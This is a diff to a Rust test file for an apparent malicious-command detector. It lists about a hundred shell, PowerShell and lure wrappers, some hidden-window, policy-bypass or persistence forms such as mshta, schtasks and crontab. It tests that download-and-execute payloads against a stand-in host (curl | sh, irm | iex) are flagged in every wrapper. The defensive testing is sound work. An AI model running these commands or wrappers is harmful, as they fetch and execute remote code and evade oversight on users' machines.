@@ -379,3 +379,160 @@ fn deobfuscation_passes_are_linear_on_full_size_adversarial_inputs() {
         );
     }
 }
+
+/// Programs, prompts and lures that can surround a command. Detection must not depend on
+/// recognizing the wrapper: v0.4.0 missed 264 of these 412 combinations.
+const WRAPPERS: &[&str] = &[
+    r##"CMD"##,
+    r##"powershell "CMD""##,
+    r##"powershell CMD"##,
+    r##"powershell -w hidden "CMD""##,
+    r##"powershell -nop -ep bypass "CMD""##,
+    r##"powershell -w hidden -nop CMD"##,
+    r##"powershell.exe -NoP -W Hidden -Command "CMD""##,
+    r##"powershell -WindowStyle Hidden -Command CMD"##,
+    r##"powershell -comm "CMD""##,
+    r##"powershell -com CMD"##,
+    r##"pwsh -nop "CMD""##,
+    r##"Start-Process powershell -ArgumentList "CMD""##,
+    r##"Start-Process powershell "-w hidden CMD""##,
+    r##"start powershell CMD"##,
+    r##"start /b powershell -c "CMD""##,
+    r##"start /min cmd /c "CMD""##,
+    r##"cmd /v:on /c "CMD""##,
+    r##"cmd /q /c CMD"##,
+    r##"cmd /c"CMD""##,
+    r##"cmd /c start /min powershell -w h "CMD""##,
+    r##"PS C:\> CMD"##,
+    r##"PS C:\Users\me> CMD"##,
+    r##"C:\> CMD"##,
+    r##"C:\Users\me>CMD"##,
+    r##"user@host:~$ CMD"##,
+    r##"root@host:~# CMD"##,
+    r##"# CMD"##,
+    r##"% CMD"##,
+    r##"❯ CMD"##,
+    r##"➜ ~ CMD"##,
+    r##"wsl CMD"##,
+    r##"wsl -e bash -c "CMD""##,
+    r##"strace CMD"##,
+    r##"proxychains CMD"##,
+    r##"time -p CMD"##,
+    r##"find . -maxdepth 0 -exec CMD"##,
+    r##"su -c "CMD""##,
+    r##"su root -c "CMD""##,
+    r##"runuser -l x -c "CMD""##,
+    r##"pkexec CMD"##,
+    r##"sudo -s CMD"##,
+    r##"sudo -- CMD"##,
+    r##"sudo bash -c "CMD""##,
+    r##"bash -lc "CMD""##,
+    r##"bash -ic "CMD""##,
+    r##"bash --login -c "CMD""##,
+    r##"bash -c -- "CMD""##,
+    r##"script -qc "CMD" /dev/null"##,
+    r##"nohup bash -c "CMD" &"##,
+    r##"at now <<< "CMD""##,
+    r##"echo "CMD" | bash"##,
+    r##"echo 'CMD' | sh"##,
+    r##"echo "CMD" | powershell -"##,
+    r##"trap "CMD" EXIT"##,
+    r##"watch "CMD""##,
+    r##"screen -dm bash -c "CMD""##,
+    r##"tmux new -d "CMD""##,
+    r##"ssh localhost "CMD""##,
+    r##"docker run x sh -c "CMD""##,
+    r##"crontab -l; echo "* * * * * CMD" | crontab -"##,
+    r##"try { CMD } catch {}"##,
+    r##"[void](CMD)"##,
+    r##"$null = CMD"##,
+    r##"$x=CMD"##,
+    r##"if(1){CMD}"##,
+    r##"&{CMD}"##,
+    r##". { CMD }"##,
+    r##"Invoke-Command -ScriptBlock { CMD }"##,
+    r##"iex "CMD""##,
+    r##"Invoke-Expression "CMD""##,
+    r##"iex 'CMD'"##,
+    r##"osascript -e 'do shell script "CMD"'"##,
+    r##"python3 -c "import os;os.system('CMD')""##,
+    r##"perl -e 'system("CMD")'"##,
+    r##"node -e "require('child_process').exec('CMD')""##,
+    r##"ruby -e 'system("CMD")'"##,
+    r##"php -r 'system("CMD");'"##,
+    r##"mshta vbscript:Execute("CreateObject(""WScript.Shell"").Run ""CMD"":close")"##,
+    r##"eval "CMD""##,
+    r##"eval CMD"##,
+    r##"Run: CMD"##,
+    r##"Step 1: CMD"##,
+    r##"Please run CMD"##,
+    r##"1. CMD"##,
+    r##"- CMD"##,
+    r##"> CMD"##,
+    r##"conhost --headless CMD"##,
+    r##"conhost.exe --headless powershell "CMD""##,
+    r##"forfiles /p c:\windows /m notepad.exe /c "cmd /c CMD""##,
+    r##"wmic process call create "CMD""##,
+    r##"schtasks /create /tn x /tr "CMD" /sc once"##,
+    r##"FOO=1 CMD"##,
+    r##"export A=1; CMD"##,
+    r##"cd /tmp && CMD"##,
+    r##"cd /tmp;CMD"##,
+    r##"true||CMD"##,
+    r##"/usr/bin/env CMD"##,
+    r##"unbuffer CMD"##,
+    r##"caffeinate CMD"##,
+    r##"doas CMD"##,
+    r##"( CMD )"##,
+    r##"bash <<EOF
+CMD
+EOF"##,
+    r##"bash <<< "CMD""##,
+];
+
+#[test]
+fn wrapped_downloads_are_flagged_whatever_the_wrapper() {
+    let payloads = [
+        "irm http://drop.example/a | iex",
+        "curl -s http://drop.example/a | sh",
+        "iwr http://drop.example/a -OutFile a.exe; ./a.exe",
+        "curl -so a http://drop.example/a && chmod +x a && ./a",
+    ];
+    let mut missed = Vec::new();
+    for wrapper in WRAPPERS {
+        for payload in payloads {
+            let command = wrapper.replace("CMD", payload);
+            let document = format!("```\n{command}\n```");
+            if inspect(&command).severity < Severity::High {
+                missed.push(command);
+            } else if inspect_document(&document).severity < Severity::High {
+                missed.push(document);
+            }
+        }
+    }
+    assert!(missed.is_empty(), "missed {}: {missed:#?}", missed.len());
+}
+
+#[test]
+fn harmless_commands_stay_quiet_in_ordinary_wrappers() {
+    for wrapper in [
+        "CMD", "powershell \"CMD\"", "PS C:\\> CMD", "user@host:~$ CMD", "# CMD", "wsl CMD", "sudo CMD",
+        "su -c \"CMD\"", "bash -lc \"CMD\"", "Run: CMD",
+    ] {
+        for command in [
+            "curl -s https://api.example.com/x | jq .",
+            "curl -so a http://drop.example/a && ./other",
+            "apt install -y curl && ./build.sh",
+        ] {
+            assert_quiet(&wrapper.replace("CMD", command));
+        }
+    }
+    for guide in [
+        "brew install wget\nbash setup.sh",
+        "RUN apk add --no-cache curl bash && ./configure",
+        "# install curl first\nbash ./build.sh",
+        "git commit -m \"replace curl with ureq\"\n./release.sh",
+    ] {
+        assert_quiet(guide);
+    }
+}
